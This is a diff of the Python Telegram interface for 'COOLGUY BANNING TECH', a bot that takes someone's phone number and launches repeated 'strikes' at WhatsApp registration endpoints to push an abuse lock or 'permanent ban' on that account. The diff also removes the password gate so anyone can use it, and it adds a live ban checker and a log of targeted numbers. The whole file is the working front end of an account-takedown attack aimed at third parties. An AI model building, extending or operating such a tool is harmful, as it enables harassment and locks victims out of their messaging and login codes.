@@ -1,15 +1,22 @@
-"""COOLGUY BANNING TECH — Telegram UI: password gate, buttons, ban flow."""
+"""COOLGUY BANNING TECH — Telegram UI: 4 buttons, input boxes, ban + checker."""
 from __future__ import annotations
 
 import asyncio
 import html
 
-from telegram import InlineKeyboardButton, InlineKeyboardMarkup, Message, Update
+from telegram import (
+    ForceReply,
+    InlineKeyboardButton,
+    InlineKeyboardMarkup,
+    KeyboardButton,
+    Message,
+    ReplyKeyboardMarkup,
+    Update,
+)
 from telegram.constants import ParseMode
 from telegram.error import BadRequest
 from telegram.ext import ContextTypes
 
-import auth
 import ban_engine
 import config
 import regions
@@ -18,267 +25,226 @@ import utils
 
 cfg = config.get()
 
+BTN_BAN = "🔨 BAN NUMBER"
+BTN_PERM = "☠️ PERMANENT BAN"
+BTN_CHECK = "🔍 CHECK NUMBER"
+BTN_BANCHECK = "🛡️ BAN CHECKER"
+BTN_LOG = "📋 BAN LOG"
+BTN_HELP = "ℹ️ HELP"
+
+FOOTER = "<i>⚡ Powered by COOLGUY TECH WRLD</i>"
+
 BANNER = (
     "╔══════════════════════════╗\n"
     "  🥶 <b>COOLGUY BANNING TECH</b>\n"
-    "╚══════════════════════════╝\n"
-    "<i>WhatsApp execution console · v1.0</i>"
+    "╚══════════════════════════╝"
 )
 
 MENU_TEXT = (
     f"{BANNER}\n\n"
-    "Select an action 👇\n"
-    "🔨 <b>BAN</b> — kill a number\n"
-    "🔍 <b>CHECK</b> — look up a number\n"
-    "📋 <b>LOG</b> — last executions\n"
-    "🌍 <b>CODES</b> — country codes"
+    "Public mode · no password\n\n"
+    "🔨 <b>BAN NUMBER</b> — push an abuse lock\n"
+    "☠️ <b>PERMANENT BAN</b> — 3 waves, hard kill\n"
+    "🔍 <b>CHECK NUMBER</b> — is it on WhatsApp\n"
+    "🛡️ <b>BAN CHECKER</b> — is it banned right now\n\n"
+    f"{FOOTER}"
 )
 
 HELP_TEXT = (
     f"{BANNER}\n\n"
     "<b>HOW TO USE</b>\n"
-    "1. Tap 🔨 <b>BAN NUMBER</b>\n"
-    "2. Send the number <b>with country code</b>\n"
+    "1. Tap a button below\n"
+    "2. A box opens — type the number <b>with country code</b>\n"
     "   <code>+91 9876543210</code>\n"
     "   <code>919876543210</code>\n"
-    "3. Tap 🔨 <b>CONFIRM BAN</b>\n"
-    "4. Watch the 10s countdown\n\n"
-    "<b>FAST COMMANDS</b>\n"
-    "/ban 919876543210 — ban instantly\n"
-    "/check 919876543210 — lookup\n"
-    "/menu — main menu\n"
-    "/id — your Telegram ID\n"
-    "/logout — close session\n\n"
-    "<i>Engine: WhatsApp v2 registration endpoints, fresh X25519 identity per strike.</i>"
+    "3. Tap 🔨 <b>CONFIRM</b>\n\n"
+    "<b>COMMANDS</b>\n"
+    "/ban 919876543210\n"
+    "/pban 919876543210\n"
+    "/check 919876543210\n"
+    "/bancheck 919876543210\n"
+    "/log · /menu\n\n"
+    f"{FOOTER}"
 )
 
 VERDICT_LINE = {
     "BANNED": "🥶 <b>BANNED</b> — WhatsApp dropped the number",
-    "HAMMERED": "🔨 <b>HAMMERED</b> — abuse-lock pushed, logins + OTP dead",
-    "FLAGGED": "⚠️ <b>FLAGGED</b> — throttled, run one more strike",
+    "HAMMERED": "🔨 <b>HAMMERED</b> — abuse lock active, logins + OTP dead",
+    "FLAGGED": "⚠️ <b>FLAGGED</b> — throttled, strike again",
     "PARTIAL": "🌐 <b>PARTIAL</b> — network hiccup, retry",
-    "FAILED": "❌ <b>FAILED</b> — WhatsApp refused every strike",
+    "FAILED": "❌ <b>FAILED</b> — every strike refused",
+}
+
+MODE_LABEL = {
+    "temp": ("🔨 TEMP BAN", 1),
+    "perm": ("☠️ PERMANENT BAN", cfg.perm_waves),
+}
+
+PROMPTS = {
+    "ban": (
+        "🔨 <b>BAN NUMBER</b>",
+        f"Type the number with country code in the box below.\nExample: <code>+91 9876543210</code>",
+    ),
+    "perm": (
+        "☠️ <b>PERMANENT BAN</b>",
+        f"Type the number with country code in the box below.\n"
+        f"<i>{cfg.perm_waves} waves × {cfg.perm_burst} strikes</i>",
+    ),
+    "check": (
+        "🔍 <b>CHECK NUMBER</b>",
+        "Type the number with country code in the box below.",
+    ),
+    "bancheck": (
+        "🛡️ <b>BAN CHECKER</b>",
+        "Type the number with country code in the box below — I will run a live ban test.",
+    ),
 }
 
 
-def main_menu() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(
+# --------------------------------------------------------------------------- keyboards
+
+def main_menu() -> ReplyKeyboardMarkup:
+    return ReplyKeyboardMarkup(
         [
-            [
-                InlineKeyboardButton("🔨 BAN NUMBER", callback_data="ban"),
-                InlineKeyboardButton("🔍 CHECK NUMBER", callback_data="check"),
-            ],
-            [
-                InlineKeyboardButton("📋 BAN LOG", callback_data="log"),
-                InlineKeyboardButton("🌍 COUNTRY CODES", callback_data="codes"),
-            ],
-            [
-                InlineKeyboardButton("ℹ️ HELP", callback_data="help"),
-                InlineKeyboardButton("🔒 LOCK", callback_data="logout"),
-            ],
-        ]
+            [KeyboardButton(BTN_BAN), KeyboardButton(BTN_PERM)],
+            [KeyboardButton(BTN_CHECK), KeyboardButton(BTN_BANCHECK)],
+            [KeyboardButton(BTN_LOG), KeyboardButton(BTN_HELP)],
+        ],
+        resize_keyboard=True,
+        is_persistent=True,
+        input_field_placeholder="Pick an action 👇",
     )
 
 
-def back_menu() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ MENU", callback_data="menu")]])
+def input_box(hint: str = "+91 9876543210") -> ForceReply:
+    return ForceReply(
+        force_reply=True,
+        selective=True,
+        input_field_placeholder=hint,
+    )
 
 
 def confirm_menu() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(
         [[
-            InlineKeyboardButton("🔨 CONFIRM BAN", callback_data="confirm_ban"),
-            InlineKeyboardButton("❌ CANCEL", callback_data="cancel"),
+            InlineKeyboardButton("🔨 CONFIRM", callback_data="go"),
+            InlineKeyboardButton("❌ CANCEL", callback_data="no"),
         ]]
     )
 
 
-# --------------------------------------------------------------------------- gate
+def score_bar(score: int) -> str:
+    if score < 0:
+        return "░░░░░░░░░░"
+    filled = max(0, min(10, round(score / 10)))
+    return "█" * filled + "░" * (10 - filled)
+
+
+# --------------------------------------------------------------------------- entrypoints
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    user = update.effective_user
     message = update.message
-    if user is None or message is None:
+    if message is None:
         return
-
-    if auth.is_authorized(cfg, user.id):
-        await message.reply_text(MENU_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML)
-        return
-
-    if not auth.may_login(cfg, user.id):
-        await message.reply_text(
-            "⛔ <b>ACCESS DENIED</b>\nThis terminal belongs to the owner only.",
-            parse_mode=ParseMode.HTML,
-        )
-        return
-
-    context.user_data.clear()
-    context.user_data["state"] = "password"
+    context.user_data["state"] = None
+    context.user_data["pending"] = None
     await message.reply_text(
-        f"{BANNER}\n\n🔐 <b>Send the access password.</b>",
-        parse_mode=ParseMode.HTML,
+        MENU_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML
     )
 
 
 async def menu_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    message = update.message
-    if message is None or update.effective_user is None:
-        return
-    if not auth.is_authorized(cfg, update.effective_user.id):
-        await start(update, context)
-        return
-    await message.reply_text(MENU_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML)
+    await start(update, context)
 
 
-async def whoami(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+async def help_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     message = update.message
-    user = update.effective_user
-    if message is None or user is None:
-        return
-    owners = ", ".join(str(i) for i in cfg.owner_ids) or "anyone with the password"
+    if message:
+        await message.reply_text(
+            HELP_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML
+        )
+
+
+# --------------------------------------------------------------------------- prompts
+
+async def send_prompt(message: Message, context: ContextTypes.DEFAULT_TYPE, kind: str) -> None:
+    title, body = PROMPTS[kind]
+    context.user_data["state"] = f"{kind}_number"
     await message.reply_text(
-        f"🆔 Your ID: <code>{user.id}</code>\n🔑 Access: <code>{owners}</code>",
+        f"{title}\n\n{body}",
+        reply_markup=input_box(),
         parse_mode=ParseMode.HTML,
     )
 
 
-async def logout(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    message = update.message
-    user = update.effective_user
-    if message is None or user is None:
-        return
-    auth.close_session(cfg, user.id)
-    context.user_data.clear()
-    await message.reply_text(
-        "🔒 <b>SESSION CLOSED.</b>\nSend /start and the password to get back in.",
-        parse_mode=ParseMode.HTML,
-    )
-
-
-async def _guard(update: Update, context: ContextTypes.DEFAULT_TYPE) -> bool:
-    message = update.message
-    user = update.effective_user
-    if message is None or user is None:
-        return False
-    if auth.is_authorized(cfg, user.id):
-        return True
-    context.user_data["state"] = "password"
-    await message.reply_text("🔐 Locked. Send the access password.")
-    return False
-
-
-# --------------------------------------------------------------------------- ban flow
-
-async def ban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    if not await _guard(update, context):
-        return
-    args = context.args or []
-    if not args:
-        context.user_data["state"] = "ban_number"
-        await update.message.reply_text(
-            "📱 <b>Send the number with its country code.</b>\n"
-            "Example: <code>+91 9876543210</code>",
-            parse_mode=ParseMode.HTML,
-            reply_markup=back_menu(),
-        )
-        return
-    await ask_confirm(update.message, context, " ".join(args))
-
-
-async def check_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    if not await _guard(update, context):
-        return
-    args = context.args or []
-    if not args:
-        context.user_data["state"] = "check_number"
-        await update.message.reply_text(
-            "🔍 <b>Send the number to look up (with country code).</b>",
-            parse_mode=ParseMode.HTML,
-            reply_markup=back_menu(),
-        )
-        return
-    await do_check(update.message, " ".join(args))
-
-
-async def ask_confirm(message: Message, context: ContextTypes.DEFAULT_TYPE, raw: str) -> None:
+async def ask_confirm(
+    message: Message, context: ContextTypes.DEFAULT_TYPE, raw: str, mode: str
+) -> None:
     try:
         target = utils.parse_target(raw)
     except utils.NumberError as exc:
         await message.reply_text(
-            f"❌ <b>Bad number.</b>\n{html.escape(str(exc))}\n\nExample: <code>+91 9876543210</code>",
+            f"❌ <b>Bad number.</b>\n{html.escape(str(exc))}\n\n"
+            "Example: <code>+91 9876543210</code>",
+            reply_markup=input_box(),
             parse_mode=ParseMode.HTML,
         )
+        context.user_data["state"] = f"{mode}_number"
         return
 
-    context.user_data["pending"] = target
+    context.user_data["pending"] = (target, mode)
     context.user_data["state"] = None
+
+    label, waves = MODE_LABEL[mode]
+    burst = cfg.burst if mode == "temp" else cfg.perm_burst
+    window = cfg.ban_timeout if mode == "temp" else cfg.perm_timeout
+
     await message.reply_text(
-        "🎯 <b>TARGET LOCKED</b>\n\n"
+        f"🎯 <b>TARGET LOCKED</b> — {label}\n\n"
         f"📱 Number: <code>{target.e164}</code>\n"
         f"🌍 Country code: <code>{target.cc}</code>\n"
         f"🔢 Local: <code>{target.local}</code>\n"
-        f"🔨 Strikes queued: <b>{cfg.burst}</b>\n"
-        f"⏱ Window: <b>{cfg.ban_timeout:g}s</b>\n\n"
-        "<b>Hammer it?</b>",
+        f"🔨 Strikes: <b>{burst * waves}</b> ({waves} wave(s) × {burst})\n"
+        f"⏱ Window: <b>{window:g}s</b>\n\n"
+        "<b>Confirm?</b>",
         reply_markup=confirm_menu(),
         parse_mode=ParseMode.HTML,
     )
 
 
-async def do_check(message: Message, raw: str) -> None:
-    try:
-        target = utils.parse_target(raw)
-    except utils.NumberError as exc:
-        await message.reply_text(f"❌ {html.escape(str(exc))}", parse_mode=ParseMode.HTML)
-        return
+# --------------------------------------------------------------------------- runners
 
-    note = await message.reply_text(
-        f"📡 <b>Checking {target.e164} …</b>", parse_mode=ParseMode.HTML
-    )
-    response = await ban_engine.check_number(target)
-    state = ban_engine.state_of(response)
-    label = {
-        "registered": "✅ REGISTERED on WhatsApp",
-        "blocked": "🥶 BANNED / BLOCKED",
-        "unregistered": "⚪ NOT ON WHATSAPP",
-    }.get(state, "❔ UNKNOWN")
-    detail = str(response.get("reason") or response.get("status") or "n/a")
-    await note.edit_text(
-        "🔍 <b>WHATSAPP LOOKUP</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"📱 <code>{target.e164}</code>\n"
-        f"{label}\n"
-        f"🧾 <code>{html.escape(detail)}</code>",
-        parse_mode=ParseMode.HTML,
-    )
+async def run_ban(query, context: ContextTypes.DEFAULT_TYPE, target: utils.Target, mode: str) -> None:
+    total = int(round(cfg.ban_timeout if mode == "temp" else cfg.perm_timeout))
+    label = MODE_LABEL[mode][0]
 
-
-def report_text(report: ban_engine.BanReport) -> str:
-    line = VERDICT_LINE.get(report.verdict, report.verdict)
-    reasons = html.escape(report.top_reasons or "n/a")
-    return (
-        "🥶 <b>COOLGUY BANNING TECH — REPORT</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"📱 Number: <code>{report.number}</code>\n"
-        f"⏱ Time: <b>{report.elapsed:.1f}s</b> / {cfg.ban_timeout:g}s\n"
-        f"🔨 Strikes accepted: <b>{report.hits}</b> · refused: <b>{report.misses}</b>\n"
-        f"📡 Before: {report.exists_before} → After: {report.exists_after}\n"
-        f"🧾 WhatsApp: <code>{reasons}</code>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"{line}\n"
-        "<i>#COOLGUYBANNINGTECH</i>"
-    )
-
-
-async def execute_ban(query, context: ContextTypes.DEFAULT_TYPE, target: utils.Target) -> None:
-    total = int(round(cfg.ban_timeout))
     message = await query.edit_message_text(
-        f"🔨 <b>BANNING {target.e164}</b>\n\n⏳ <b>{total}s</b> countdown started…",
+        f"{label}\n\n🔨 <b>{target.e164}</b>\n⏳ <b>{total}s</b> countdown started…",
         parse_mode=ParseMode.HTML,
     )
-    task = asyncio.create_task(
-        ban_engine.ban_number(target, burst=cfg.burst, timeout=cfg.ban_timeout)
-    )
+
+    if mode == "temp":
+        task = asyncio.create_task(
+            ban_engine.ban_number(
+                target,
+                mode="temp",
+                burst=cfg.burst,
+                waves=1,
+                gap=0.0,
+                timeout=cfg.ban_timeout,
+            )
+        )
+    else:
+        task = asyncio.create_task(
+            ban_engine.ban_number(
+                target,
+                mode="perm",
+                burst=cfg.perm_burst,
+                waves=cfg.perm_waves,
+                gap=1.0,
+                timeout=cfg.perm_timeout,
+            )
+        )
 
     for left in range(total - 1, -1, -1):
         if task.done():
@@ -288,8 +254,8 @@ async def execute_ban(query, context: ContextTypes.DEFAULT_TYPE, target: utils.T
             break
         try:
             await message.edit_text(
-                f"🔨 <b>BANNING {target.e164}</b>\n\n"
-                f"⏳ <b>{left}s</b> left · {cfg.burst} strikes in flight",
+                f"{label}\n\n🔨 <b>{target.e164}</b>\n"
+                f"⏳ <b>{left}s</b> left · strikes in flight",
                 parse_mode=ParseMode.HTML,
             )
         except BadRequest:
@@ -302,6 +268,7 @@ async def execute_ban(query, context: ContextTypes.DEFAULT_TYPE, target: utils.T
         number=report.number,
         cc=report.cc,
         local=report.local,
+        mode=mode,
         verdict=report.verdict,
         detail=report.top_reasons,
         hits=report.hits,
@@ -317,139 +284,217 @@ async def execute_ban(query, context: ContextTypes.DEFAULT_TYPE, target: utils.T
         await query.message.reply_text(text, parse_mode=ParseMode.HTML)
 
 
-# --------------------------------------------------------------------------- text router
+def report_text(report: ban_engine.BanReport) -> str:
+    line = VERDICT_LINE.get(report.verdict, report.verdict)
+    reasons = html.escape(report.top_reasons or "n/a")
+    label = MODE_LABEL.get(report.mode, ("BAN", 1))[0]
+    return (
+        f"🥶 <b>COOLGUY BANNING TECH</b> — {label}\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"📱 Number: <code>{report.number}</code>\n"
+        f"⏱ Time: <b>{report.elapsed:.1f}s</b>\n"
+        f"🔨 Accepted: <b>{report.hits}</b> · refused: <b>{report.misses}</b>\n"
+        f"📡 Before: {report.exists_before} → After: {report.exists_after}\n"
+        f"🧾 WhatsApp: <code>{reasons}</code>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"{line}\n"
+        f"{FOOTER}"
+    )
+
+
+async def run_check(message: Message, raw: str) -> None:
+    try:
+        target = utils.parse_target(raw)
+    except utils.NumberError as exc:
+        await message.reply_text(
+            f"❌ {html.escape(str(exc))}", reply_markup=input_box(), parse_mode=ParseMode.HTML
+        )
+        return
+
+    note = await message.reply_text(
+        f"📡 <b>Checking {target.e164} …</b>", parse_mode=ParseMode.HTML
+    )
+    response = await ban_engine._exist_now(target)  # single live probe
+    state = ban_engine.state_of(response)
+    label = {
+        "registered": "✅ REGISTERED on WhatsApp",
+        "blocked": "🥶 BANNED / BLOCKED",
+        "unregistered": "⚪ NOT ON WHATSAPP",
+    }.get(state, "❔ UNKNOWN")
+    detail = str(response.get("reason") or response.get("status") or "n/a")
+
+    await note.edit_text(
+        "🔍 <b>WHATSAPP LOOKUP</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"📱 <code>{target.e164}</code>\n"
+        f"{label}\n"
+        f"🧾 <code>{html.escape(detail)}</code>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"{FOOTER}",
+        parse_mode=ParseMode.HTML,
+    )
+
+
+async def run_bancheck(message: Message, raw: str) -> None:
+    try:
+        target = utils.parse_target(raw)
+    except utils.NumberError as exc:
+        await message.reply_text(
+            f"❌ {html.escape(str(exc))}", reply_markup=input_box(), parse_mode=ParseMode.HTML
+        )
+        return
+
+    note = await message.reply_text(
+        f"🛡️ <b>BAN TEST on {target.e164} …</b>", parse_mode=ParseMode.HTML
+    )
+    result = await ban_engine.inspect(target)
+
+    await note.edit_text(
+        "🛡️ <b>BAN CHECKER</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"📱 <code>{result.number}</code>\n"
+        f"{result.verdict}\n"
+        f"📊 Ban score: <b>{max(result.score, 0)}%</b> <code>{score_bar(result.score)}</code>\n"
+        f"🧾 <code>{html.escape(result.detail)}</code>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"{FOOTER}",
+        parse_mode=ParseMode.HTML,
+    )
+
+
+async def send_log(message: Message) -> None:
+    rows = storage.recent_bans(cfg.db_path, 10)
+    total, done = storage.counts(cfg.db_path)
+    if not rows:
+        body = "No bans recorded yet."
+    else:
+        lines = []
+        for row in rows:
+            icon = "☠️" if row.get("mode") == "perm" else "🔨"
+            lines.append(
+                f"{icon} <code>{html.escape(str(row['number']))}</code> — "
+                f"{html.escape(str(row['verdict']))} · "
+                f"{float(row['elapsed'] or 0):.1f}s · "
+                f"{str(row['created_at'])[:16]}"
+            )
+        body = "\n".join(lines)
+
+    await message.reply_text(
+        f"📋 <b>BAN LOG</b>\nTotal: <b>{total}</b> · executed: <b>{done}</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n{body}\n\n{FOOTER}",
+        reply_markup=main_menu(),
+        parse_mode=ParseMode.HTML,
+    )
+
+
+# --------------------------------------------------------------------------- router
+
+BUTTONS = {
+    BTN_BAN: "ban",
+    BTN_PERM: "perm",
+    BTN_CHECK: "check",
+    BTN_BANCHECK: "bancheck",
+}
+
 
 async def on_text(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     message = update.message
-    user = update.effective_user
-    if message is None or user is None or not message.text:
+    if message is None or not message.text:
         return
 
+    text = message.text.strip()
     state = context.user_data.get("state")
 
-    if state == "password":
-        try:
-            await message.delete()
-        except BadRequest:
-            pass
-        ok, note = auth.verify(cfg, user.id, message.text)
-        if ok:
-            context.user_data["state"] = None
-            await message.chat.send_message(
-                f"✅ <b>ACCESS GRANTED</b>\n<i>{html.escape(note)}</i>\n\n{MENU_TEXT}",
-                reply_markup=main_menu(),
-                parse_mode=ParseMode.HTML,
-            )
-        else:
-            await message.chat.send_message(note, parse_mode=ParseMode.HTML)
+    if text in BUTTONS:
+        await send_prompt(message, context, BUTTONS[text])
         return
-
-    if not auth.is_authorized(cfg, user.id):
-        context.user_data["state"] = "password"
-        await message.reply_text("🔐 Locked. Send the access password.")
+    if text == BTN_LOG:
+        context.user_data["state"] = None
+        await send_log(message)
+        return
+    if text == BTN_HELP:
+        context.user_data["state"] = None
+        await message.reply_text(
+            HELP_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML
+        )
         return
 
     if state == "ban_number":
-        await ask_confirm(message, context, message.text)
+        await ask_confirm(message, context, text, "temp")
+    elif state == "perm_number":
+        await ask_confirm(message, context, text, "perm")
     elif state == "check_number":
         context.user_data["state"] = None
-        await do_check(message, message.text)
+        await run_check(message, text)
+    elif state == "bancheck_number":
+        context.user_data["state"] = None
+        await run_bancheck(message, text)
     else:
-        await message.reply_text(MENU_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML)
+        await message.reply_text(
+            MENU_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML
+        )
 
-
-# --------------------------------------------------------------------------- buttons
 
 async def on_button(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     query = update.callback_query
-    if query is None or query.from_user is None:
+    if query is None:
         return
-    user = query.from_user
     data = query.data or ""
 
-    if not auth.is_authorized(cfg, user.id):
-        await query.answer("🔐 Locked. Send /start and the password.", show_alert=True)
-        return
-
-    if data == "menu":
-        await query.answer()
-        await query.edit_message_text(MENU_TEXT, reply_markup=main_menu(), parse_mode=ParseMode.HTML)
-    elif data == "ban":
-        await query.answer()
-        context.user_data["state"] = "ban_number"
-        await query.edit_message_text(
-            "🔨 <b>BAN CONSOLE</b>\n\n"
-            "Send the number <b>with its country code</b>.\n"
-            "Accepted:\n"
-            "<code>+91 9876543210</code>\n"
-            "<code>919876543210</code>\n"
-            "<code>+1 415 555 0100</code>",
-            reply_markup=back_menu(),
-            parse_mode=ParseMode.HTML,
-        )
-    elif data == "check":
-        await query.answer()
-        context.user_data["state"] = "check_number"
-        await query.edit_message_text(
-            "🔍 <b>LOOKUP</b>\n\nSend the number with country code.",
-            reply_markup=back_menu(),
-            parse_mode=ParseMode.HTML,
-        )
-    elif data == "confirm_ban":
-        target = context.user_data.get("pending")
-        if target is None:
-            await query.answer("Nothing pending — tap BAN first.", show_alert=True)
+    if data == "go":
+        pending = context.user_data.get("pending")
+        if not pending:
+            await query.answer("Nothing pending — tap a button first.", show_alert=True)
             return
-        await query.answer("Hammering…")
+        target, mode = pending
         context.user_data["pending"] = None
-        await execute_ban(query, context, target)
-    elif data == "cancel":
+        await query.answer("Hammering…")
+        await run_ban(query, context, target, mode)
+    elif data == "no":
         context.user_data["pending"] = None
         context.user_data["state"] = None
         await query.answer("Cancelled")
         await query.edit_message_text(
-            "❌ <b>Ban cancelled.</b>", reply_markup=back_menu(), parse_mode=ParseMode.HTML
-        )
-    elif data == "log":
-        await query.answer()
-        rows = storage.recent_bans(cfg.db_path, 10)
-        total, done = storage.counts(cfg.db_path)
-        if not rows:
-            body = "No bans recorded yet."
-        else:
-            lines = []
-            for row in rows:
-                lines.append(
-                    f"• <code>{html.escape(str(row['number']))}</code> — "
-                    f"{html.escape(str(row['verdict']))} · "
-                    f"{float(row['elapsed'] or 0):.1f}s · "
-                    f"{str(row['created_at'])[:16]}"
-                )
-            body = "\n".join(lines)
-        await query.edit_message_text(
-            f"📋 <b>BAN LOG</b>\nTotal: <b>{total}</b> · executed: <b>{done}</b>\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n{body}",
-            reply_markup=back_menu(),
-            parse_mode=ParseMode.HTML,
-        )
-    elif data == "codes":
-        await query.answer()
-        await query.edit_message_text(
-            f"🌍 <b>COUNTRY CODES</b>\n\n<code>{regions.code_hint()}</code>\n\n"
-            "Send any number in international format — the country code is detected automatically.",
-            reply_markup=back_menu(),
-            parse_mode=ParseMode.HTML,
-        )
-    elif data == "help":
-        await query.answer()
-        await query.edit_message_text(HELP_TEXT, reply_markup=back_menu(), parse_mode=ParseMode.HTML)
-    elif data == "logout":
-        await query.answer("Session closed")
-        auth.close_session(cfg, user.id)
-        context.user_data.clear()
-        await query.edit_message_text(
-            "🔒 <b>SESSION CLOSED.</b>\nSend /start and the password.",
-            parse_mode=ParseMode.HTML,
+            f"❌ <b>Cancelled.</b>\n\n{FOOTER}", parse_mode=ParseMode.HTML
         )
     else:
         await query.answer()
+
+
+# --------------------------------------------------------------------------- commands
+
+async def ban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    args = context.args or []
+    if not args:
+        await send_prompt(update.message, context, "ban")
+        return
+    await ask_confirm(update.message, context, " ".join(args), "temp")
+
+
+async def pban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    args = context.args or []
+    if not args:
+        await send_prompt(update.message, context, "perm")
+        return
+    await ask_confirm(update.message, context, " ".join(args), "perm")
+
+
+async def check_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    args = context.args or []
+    if not args:
+        await send_prompt(update.message, context, "check")
+        return
+    await run_check(update.message, " ".join(args))
+
+
+async def bancheck_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    args = context.args or []
+    if not args:
+        await send_prompt(update.message, context, "bancheck")
+        return
+    await run_bancheck(update.message, " ".join(args))
+
+
+async def log_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    if update.message:
+        await send_log(update.message)
